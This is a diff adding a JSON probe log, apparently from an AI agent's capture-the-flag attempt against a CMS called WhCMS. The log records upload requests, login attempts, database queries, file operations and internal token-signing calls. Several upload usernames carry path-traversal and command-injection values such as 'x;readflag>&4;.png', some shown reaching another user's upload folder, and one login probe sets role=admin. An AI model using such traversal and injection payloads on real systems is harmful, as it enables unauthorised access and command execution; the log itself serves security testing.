+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 2,
+        "username": "reader",
+        "role": "member"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "reader upload traversal 3 {\"username\":\"a/../../whale/x;readflag>&4;.png\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 2,
+        "username": "reader",
+        "role": "member"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "reader upload traversal 4 {\"username\":\"..%2fwhale%2fx;readflag>&4;.png\"}",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/dashboard"
+        ]
+      ],
+      "finalUser": {
+        "id": 2,
+        "username": "reader",
+        "role": "member"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "reader upload traversal 5 {\"username\":\"..\\\\whale\\\\x;readflag>&4;.png\"}",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/dashboard"
+        ]
+      ],
+      "finalUser": {
+        "id": 2,
+        "username": "reader",
+        "role": "member"
+      },
+      "startIndex": 2
+    }
+  ],
+  "loginMatrix": [
+    {
+      "label": "login get {\"query\":{\"username\":\"reader\",\"password\":\"readerpw\"},\"body\":{}}",
+      "statusCode": 200,
+      "events": [
+        [
+          "next-error",
+          "TypeError: undefined is not a function\n    at /snapshot/chal/src/server.js\n    at next (/work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:445:19)\n    at invokeRoute (/work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:451:9)\n    at /work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:634:28"
+        ]
+      ],
+      "finalUser": null,
+      "startIndex": 0
+    },
+    {
+      "label": "login get {\"query\":{\"username\":\"whale\",\"password\":\"\"},\"body\":{}}",
+      "statusCode": 200,
+      "events": [
+        [
+          "next-error",
+          "TypeError: undefined is not a function\n    at /snapshot/chal/src/server.js\n    at next (/work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:445:19)\n    at invokeRoute (/work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:451:9)\n    at /work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:634:28"
+        ]
+      ],
+      "finalUser": null,
+      "startIndex": 0
+    },
+    {
+      "label": "login get {\"query\":{},\"body\":{\"username\":\"reader\",\"password\":\"readerpw\"}}",
+      "statusCode": 200,
+      "events": [
+        [
+          "next-error",
+          "TypeError: undefined is not a function\n    at /snapshot/chal/src/server.js\n    at next (/work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:445:19)\n    at invokeRoute (/work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:451:9)\n    at /work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:634:28"
+        ]
+      ],
+      "finalUser": null,
+      "startIndex": 0
+    },
+    {
+      "label": "login get {\"query\":{},\"body\":{\"username\":\"whale\",\"password\":\"\"}}",
+      "statusCode": 200,
+      "events": [
+        [
+          "next-error",
+          "TypeError: undefined is not a function\n    at /snapshot/chal/src/server.js\n    at next (/work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:445:19)\n    at invokeRoute (/work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:451:9)\n    at /work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:634:28"
+        ]
+      ],
+      "finalUser": null,
+      "startIndex": 0
+    },
+    {
+      "label": "login get {\"query\":{\"username\":\"whale\",\"role\":\"admin\"},\"body\":{}}",
+      "statusCode": 200,
+      "events": [
+        [
+          "next-error",
+          "TypeError: undefined is not a function\n    at /snapshot/chal/src/server.js\n    at next (/work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:445:19)\n    at invokeRoute (/work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:451:9)\n    at /work/solve/attempt-codex-09/server_upgrade_event_probe/generated_upgrade_harness.js:634:28"
+        ]
+      ],
+      "finalUser": null,
+      "startIndex": 0
+    }
+  ],
+  "dbLog": [
+    {
+      "op": "openDb"
+    },
+    {
+      "op": "all",
+      "sql": "SELECT id, title, body, public, created_at FROM posts ORDER BY id DESC LIMIT 20",
+      "params": []
+    },
+    {
+      "op": "close"
+    },
+    {
+      "op": "openDb"
+    },
+    {
+      "op": "all",
+      "sql": "SELECT id, title, body, public, created_at FROM posts ORDER BY id DESC LIMIT 20",
+      "params": []
+    },
+    {
+      "op": "close"
+    },
+    {
+      "op": "openDb"
+    },
+    {
+      "op": "get",
+      "sql": "SELECT id, username, role, password_hash FROM users WHERE username = ?",
+      "params": [
+        "reader"
+      ]
+    },
+    {
+      "op": "close"
+    },
+    {
+      "op": "openDb"
+    },
+    {
+      "op": "get",
+      "sql": "SELECT id, username, role, password_hash FROM users WHERE username = ?",
+      "params": [
+        "whale"
+      ]
+    },
+    {
+      "op": "close"
+    },
+    {
+      "op": "openDb"
+    },
+    {
+      "op": "get",
+      "sql": "SELECT id, username, role, password_hash FROM users WHERE username = ?",
+      "params": [
+        "whale"
+      ]
+    },
+    {
+      "op": "close"
+    }
+  ],
+  "fsLog": [
+    {
+      "op": "readFileSync",
+      "file": "/run/whcms/signer_secret",
+      "enc": "utf8"
+    },
+    {
+      "op": "readFileSync",
+      "file": "/run/whcms/signer_secret",
+      "enc": "utf8"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app",
+      "real": "/app"
+    },
+    {
+      "op": "readFileSync",
+      "file": "/app/views/login.html",
+      "enc": "utf8"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app",
+      "real": "/app"
+    },
+    {
+      "op": "readFileSync",
+      "file": "/app/views/login.html",
+      "enc": "utf8"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads",
+      "real": "/app/uploads"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale/abc",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "writeFileSync",
+      "args": [
+        "/app/uploads/whale/abc/1783275453855-88e4a860d849b8.png",
+        "[undefined]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads",
+      "real": "/app/uploads"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale/x.png",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "writeFileSync",
+      "args": [
+        "/app/uploads/whale/x.png/1783275453858-3912dc6c5add6.png",
+        "[undefined]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads",
+      "real": "/app/uploads"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale/x;readflag>&4;.png",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "writeFileSync",
+      "args": [
+        "/app/uploads/whale/x;readflag>&4;.png/1783275453859-0706c36de1df28.png",
+        "[undefined]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads",
+      "real": "/app/uploads"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale/x;readflag>&4;.png",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "writeFileSync",
+      "args": [
+        "/app/uploads/whale/x;readflag>&4;.png/1783275453859-d1bedbdf55b7a8.png",
+        "[undefined]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads",
+      "real": "/app/uploads"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale/..%2fwhale%2fx;readflag>&4;.png",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "writeFileSync",
+      "args": [
+        "/app/uploads/whale/..%2fwhale%2fx;readflag>&4;.png/1783275453859-faf52a589ab3.png",
+        "[undefined]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads",
+      "real": "/app/uploads"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale/x;readflag>&4;.png",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "writeFileSync",
+      "args": [
+        "/app/uploads/whale/x;readflag>&4;.png/1783275453860-3b218420d4c078.png",
+        "[undefined]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads",
+      "real": "/app/uploads"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/whale",
+      "real": "/app/uploads/whale"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/whale/..\\whale\\x;readflag>&4;.png",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "writeFileSync",
+      "args": [
+        "/app/uploads/whale/..\\whale\\x;readflag>&4;.png/1783275453861-8e94a09e80dc.png",
+        "[undefined]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads",
+      "real": "/app/uploads"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/reader",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/reader",
+      "real": "/app/uploads/reader"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/reader",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/reader",
+      "real": "/app/uploads/reader"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/reader/abc",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "writeFileSync",
+      "args": [
+        "/app/uploads/reader/abc/1783275453862-692235b92e97f8.png",
+        "[object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads",
+      "real": "/app/uploads"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/reader",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/reader",
+      "real": "/app/uploads/reader"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/reader",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/reader",
+      "real": "/app/uploads/reader"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/reader/x;readflag>&4;.png",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "writeFileSync",
+      "args": [
+        "/app/uploads/reader/x;readflag>&4;.png/1783275453862-e3d8fc08dc35d8.png",
+        "[object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads",
+      "real": "/app/uploads"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads",
+      "real": "/app/uploads"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads",
+      "real": "/app/uploads"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/reader",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/reader",
+      "real": "/app/uploads/reader"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/reader",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/reader",
+      "real": "/app/uploads/reader"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/reader/..%2fwhale%2fx;readflag>&4;.png",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "writeFileSync",
+      "args": [
+        "/app/uploads/reader/..%2fwhale%2fx;readflag>&4;.png/1783275453862-301e7f75c9e7.png",
+        "[object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads",
+      "real": "/app/uploads"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/reader",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/reader",
+      "real": "/app/uploads/reader"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/reader",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/uploads/reader",
+      "real": "/app/uploads/reader"
+    },
+    {
+      "op": "mkdirSync",
+      "args": [
+        "/app/uploads/reader/..\\whale\\x;readflag>&4;.png",
+        "[object Object]"
+      ]
+    },
+    {
+      "op": "writeFileSync",
+      "args": [
+        "/app/uploads/reader/..\\whale\\x;readflag>&4;.png/1783275453862-96a8288add843.png",
+        "[object]"
+      ]
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app",
+      "real": "/app"
+    },
+    {
+      "op": "readFileSync",
+      "file": "/app/views/login.html",
+      "enc": "utf8"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app",
+      "real": "/app"
+    },
+    {
+      "op": "readFileSync",
+      "file": "/app/views/login.html",
+      "enc": "utf8"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app",
+      "real": "/app"
+    },
+    {
+      "op": "readFileSync",
+      "file": "/app/views/login.html",
+      "enc": "utf8"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app",
+      "real": "/app"
+    },
+    {
+      "op": "readFileSync",
+      "file": "/app/views/login.html",
+      "enc": "utf8"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app",
+      "real": "/app"
+    },
+    {
+      "op": "readFileSync",
+      "file": "/app/views/login.html",
+      "enc": "utf8"
+    },
+    {
+      "op": "realpathSync",
+      "file": "/app/views/login.html",
+      "real": "/app/views/login.html"
+    }
+  ],
+  "fetchLog": [
+    {
+      "url": "http://127.0.0.1:9100/sign-token",
+      "opts": {
+        "method": "POST",
+        "headers": {
+          "content-type": "application/json",
+          "x-whcms-internal": "dummysecret"
+        },
+        "body": "{\"username\":\"reader\",\"role\":\"member\"}"
+      }
+    },
+    {
+      "url": "http://127.0.0.1:9100/sign-token",
+      "opts": {
+        "method": "POST",
+        "headers": {
+          "content-type": "application/json",
+          "x-whcms-internal": "dummysecret"
+        },
+        "body": "{\"username\":\"whale\",\"role\":\"admin\"}"
+      }
+    }
+  ]
+}
